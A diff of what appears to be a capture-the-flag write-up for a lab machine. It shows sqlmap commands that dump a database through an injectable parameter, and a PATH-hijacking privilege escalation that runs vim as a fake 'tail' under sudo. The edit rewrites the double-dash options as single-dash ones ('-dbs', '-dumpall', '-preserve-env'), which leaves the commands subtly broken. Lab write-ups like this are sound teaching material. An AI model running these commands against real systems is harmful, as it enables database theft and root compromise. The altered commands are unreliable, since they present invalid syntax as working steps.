@@ -84,8 +84,8 @@ testing.
 **Step 6 — Automated SQLi testing**
 
 ```bash
-sqlmap -u http://192.168.1.120:8080/mercuryfacts/ --dbs --batch
-sqlmap -u http://192.168.1.120:8080/mercuryfacts -D mercury --dump-all --batch
+sqlmap -u http://192.168.1.120:8080/mercuryfacts/ -dbs -batch
+sqlmap -u http://192.168.1.120:8080/mercuryfacts -D mercury -dumpall -batch
 ```
 
 Result: the `fact id` parameter was confirmed injectable (MySQL, time-based
@@ -160,7 +160,7 @@ The script calls `tail` without an absolute path — it trusts whatever
 ```bash
 ln -s /usr/bin/vim tail
 export PATH=$(pwd):$PATH
-sudo --preserve-env=PATH /usr/bin/check_syslog.sh
+sudo -preserve-env=PATH /usr/bin/check_syslog.sh
 ```
 
 This creates a fake `tail` in the current directory that's actually `vim`,
